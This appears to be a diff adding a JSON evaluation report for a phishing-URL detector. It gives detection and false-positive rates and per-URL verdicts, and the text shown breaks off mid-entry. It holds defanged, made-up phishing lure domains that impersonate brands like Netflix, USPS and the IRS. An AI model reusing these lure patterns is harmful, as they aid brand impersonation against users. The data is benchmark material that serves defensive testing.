@@ -1,0 +1,3009 @@
+{
+    "totalNormalTested": 105,
+    "normalSafeAllowed": 101,
+    "normalWronglyFlaggedTotal": 4,
+    "normalFlaggedRisky": 4,
+    "normalBlocked": 0,
+    "falsePositiveRatePct": 3.8,
+    "totalPhishingTested": 107,
+    "phishingCaughtTotal": 98,
+    "phishingBlocked": 32,
+    "phishingFlaggedRisky": 66,
+    "phishingMissedSafe": 9,
+    "phishingDetectionRatePct": 91.5,
+    "phishingMissRatePct": 8.4,
+    "medianLatencyMs": 1,
+    "note": "Text-only offline evaluation of DetectionEngine with default PolicySettings and empty allow/block lists. No URLs were opened.",
+    "wronglyFlaggedNormalExamples": [
+        {
+            "id": 20,
+            "expected": "NORMAL",
+            "url": "hxxps://login[.]microsoftonline[.]com/",
+            "category": "tech_big",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 59,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 97,
+            "expected": "NORMAL",
+            "url": "hxxps://abc[.]xyz/investor/",
+            "category": "normal_modern_host",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 31,
+            "topFindings": [
+                "L8:High-Abuse Top-Level Domain (.xyz)",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 98,
+            "expected": "NORMAL",
+            "url": "hxxps://local-bakery-menu[.]vercel[.]app/menu",
+            "category": "normal_modern_host",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 31,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 99,
+            "expected": "NORMAL",
+            "url": "hxxps://park-city-events[.]netlify[.]app/schedule",
+            "category": "normal_modern_host",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 31,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        }
+    ],
+    "missedPhishingExamples": [
+        {
+            "id": 194,
+            "expected": "PHISHING",
+            "url": "hxxps://netflix-billing-hold[.]com/update-payment",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 196,
+            "expected": "PHISHING",
+            "url": "hxxps://fedex-delivery-reschedule[.]net/confirm",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 197,
+            "expected": "PHISHING",
+            "url": "hxxps://usps-address-missing[.]org/redelivery",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 198,
+            "expected": "PHISHING",
+            "url": "hxxps://irs-stimulus-rebate[.]org/claim-tax",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 199,
+            "expected": "PHISHING",
+            "url": "hxxps://linkedin-profile-suspended[.]net/appeal",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 202,
+            "expected": "PHISHING",
+            "url": "hxxps://dropbox-shared-document[.]com/view-file",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 27,
+            "topFindings": [
+                "L9:High Domain Entropy (DGA-Like)",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 206,
+            "expected": "PHISHING",
+            "url": "hxxps://e-challan-traffic-fine-pay[.]com/citizen-portal",
+            "category": "generic_lure",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 28,
+            "topFindings": [
+                "L6:High Hyphen / Digit Density in Domain",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 207,
+            "expected": "PHISHING",
+            "url": "hxxps://electricity-bill-overdue[.]info/quickpay",
+            "category": "generic_lure",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 208,
+            "expected": "PHISHING",
+            "url": "hxxps://sso-corporate-vpn-renew[.]com/portal",
+            "category": "generic_lure",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 28,
+            "topFindings": [
+                "L6:High Hyphen / Digit Density in Domain",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        }
+    ],
+    "allResults": [
+        {
+            "id": 1,
+            "expected": "NORMAL",
+            "url": "hxxps://en[.]wikipedia[.]org/wiki/QR_code",
+            "category": "reference",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 2,
+            "expected": "NORMAL",
+            "url": "hxxps://en[.]wikipedia[.]org/wiki/Transport_Layer_Security",
+            "category": "reference",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 3,
+            "expected": "NORMAL",
+            "url": "hxxps://developer[.]android[.]com/training/basics/firstapp",
+            "category": "tech_docs",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 4,
+            "expected": "NORMAL",
+            "url": "hxxps://developer[.]android[.]com/privacy-and-security/security-best-practices",
+            "category": "tech_docs",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 5,
+            "expected": "NORMAL",
+            "url": "hxxps://kotlinlang[.]org/docs/coroutines-overview.html",
+            "category": "tech_docs",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 6,
+            "expected": "NORMAL",
+            "url": "hxxps://docs[.]python[.]org/3/library/urllib.parse.html",
+            "category": "tech_docs",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 7,
+            "expected": "NORMAL",
+            "url": "hxxps://developer[.]mozilla[.]org/en-US/docs/Web/HTTP/CORS",
+            "category": "tech_docs",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 8,
+            "expected": "NORMAL",
+            "url": "hxxps://github[.]com/torvalds/linux",
+            "category": "tech_docs",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 9,
+            "expected": "NORMAL",
+            "url": "hxxps://github[.]com/google/zx",
+            "category": "tech_docs",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 10,
+            "expected": "NORMAL",
+            "url": "hxxps://stackoverflow[.]com/questions/tagged/kotlin",
+            "category": "tech_docs",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 11,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]ietf[.]org/rfc/rfc3986.txt",
+            "category": "standards",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 12,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]w3[.]org/TR/WCAG22/",
+            "category": "standards",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 13,
+            "expected": "NORMAL",
+            "url": "hxxps://owasp[.]org/www-project-mobile-top-10/",
+            "category": "standards",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 14,
+            "expected": "NORMAL",
+            "url": "hxxps://csrc[.]nist[.]gov/publications/sp",
+            "category": "standards",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 15,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]google[.]com/search?q=weather+forecast",
+            "category": "tech_big",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 16,
+            "expected": "NORMAL",
+            "url": "hxxps://accounts[.]google[.]com/",
+            "category": "tech_big",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 17,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]apple[.]com/iphone/",
+            "category": "tech_big",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 18,
+            "expected": "NORMAL",
+            "url": "hxxps://support[.]apple[.]com/en-us/102561",
+            "category": "tech_big",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 19,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]microsoft[.]com/en-us/security",
+            "category": "tech_big",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 20,
+            "expected": "NORMAL",
+            "url": "hxxps://login[.]microsoftonline[.]com/",
+            "category": "tech_big",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 59,
+            "topFindings": [
+                "L12:Typosquatting / Combosquatting Lookalike",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 21,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]amazon[.]com/gp/help/customer/display.html",
+            "category": "tech_big",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 22,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]amazon[.]in/deals",
+            "category": "tech_big",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 23,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]paypal[.]com/us/home",
+            "category": "tech_big",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 24,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]paypal[.]com/signin",
+            "category": "tech_big",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 25,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]chase[.]com/personal/checking",
+            "category": "bank_official",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 26,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]hdfcbank[.]com/personal/ways-to-bank",
+            "category": "bank_official",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 27,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]icicibank[.]com/personal-banking",
+            "category": "bank_official",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 28,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]onlinesbi[.]sbi/",
+            "category": "bank_official",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 29,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]coinbase[.]com/learn",
+            "category": "crypto_official",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 30,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]binance[.]com/en/support",
+            "category": "crypto_official",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 31,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]whatsapp[.]com/features",
+            "category": "messaging",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 32,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]cloudflare[.]com/learning/security/what-is-phishing/",
+            "category": "infra",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 0,
+            "topFindings": []
+        },
+        {
+            "id": 33,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]bbc[.]com/news/technology",
+            "category": "news",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 34,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]reuters[.]com/technology/cybersecurity/",
+            "category": "news",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 35,
+            "expected": "NORMAL",
+            "url": "hxxps://apnews[.]com/hub/science",
+            "category": "news",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 36,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]npr[.]org/sections/technology/",
+            "category": "news",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 37,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]theguardian[.]com/technology",
+            "category": "news",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 38,
+            "expected": "NORMAL",
+            "url": "hxxps://arstechnica[.]com/security/",
+            "category": "news",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 39,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]usa[.]gov/agencies",
+            "category": "gov",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 40,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]irs[.]gov/payments",
+            "category": "gov",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 41,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]cdc[.]gov/health-topics.html",
+            "category": "gov",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 42,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]nasa[.]gov/missions/",
+            "category": "gov",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 43,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]gov[.]uk/browse/tax",
+            "category": "gov",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 44,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]uidai[.]gov[.]in/en/",
+            "category": "gov",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 45,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]mit[.]edu/research/",
+            "category": "edu",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 46,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]stanford[.]edu/academics/",
+            "category": "edu",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 47,
+            "expected": "NORMAL",
+            "url": "hxxps://cs[.]berkeley[.]edu/resources",
+            "category": "edu",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 48,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]ox[.]ac[.]uk/admissions",
+            "category": "edu",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 49,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]harvard[.]edu/programs/",
+            "category": "edu",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 50,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]shopify[.]com/pricing",
+            "category": "commerce",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 51,
+            "expected": "NORMAL",
+            "url": "hxxps://stripe[.]com/docs/payments/checkout",
+            "category": "commerce",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 52,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]etsy[.]com/featured",
+            "category": "commerce",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 53,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]ebay[.]com/b/Electronics/bn_7000259124",
+            "category": "commerce",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 54,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]target[.]com/c/groceries",
+            "category": "commerce",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 55,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]ikea[.]com/us/en/cat/lighting-li001/",
+            "category": "commerce",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 56,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]booking[.]com/city/gb/london.html",
+            "category": "travel",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 57,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]airbnb[.]com/help",
+            "category": "travel",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 58,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]delta[.]com/us/en/flight-status/overview",
+            "category": "travel",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 59,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]marriott[.]com/default.mi",
+            "category": "travel",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 60,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]amtrak[.]com/stations",
+            "category": "travel",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 61,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]youtube[.]com/watch?v=dQw4w9WgXcQ",
+            "category": "media",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 62,
+            "expected": "NORMAL",
+            "url": "hxxps://open[.]spotify[.]com/genre/jazz",
+            "category": "media",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 63,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]netflix[.]com/browse",
+            "category": "media",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 64,
+            "expected": "NORMAL",
+            "url": "hxxps://vimeo[.]com/staffpicks",
+            "category": "media",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 65,
+            "expected": "NORMAL",
+            "url": "hxxps://soundcloud[.]com/discover",
+            "category": "media",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 66,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]notion[.]so/product",
+            "category": "productivity",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 67,
+            "expected": "NORMAL",
+            "url": "hxxps://slack[.]com/help/categories",
+            "category": "productivity",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 68,
+            "expected": "NORMAL",
+            "url": "hxxps://zoom[.]us/download",
+            "category": "productivity",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 69,
+            "expected": "NORMAL",
+            "url": "hxxps://trello[.]com/tour",
+            "category": "productivity",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 70,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]dropbox[.]com/features",
+            "category": "productivity",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 71,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]figma[.]com/community",
+            "category": "productivity",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 72,
+            "expected": "NORMAL",
+            "url": "hxxps://linear[.]app/features",
+            "category": "productivity",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 73,
+            "expected": "NORMAL",
+            "url": "hxxps://crates[.]io/crates/serde",
+            "category": "dev_tools",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 74,
+            "expected": "NORMAL",
+            "url": "hxxps://pypi[.]org/project/requests/",
+            "category": "dev_tools",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 75,
+            "expected": "NORMAL",
+            "url": "hxxps://www[.]npmjs[.]com/package/typescript",
+            "category": "dev_tools",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 76,
+            "expected": "NORMAL",
+            "url": "hxxps://hub[.]docker[.]com/_/postgres",
+            "category": "dev_tools",
+            "verdict": "SAFE",
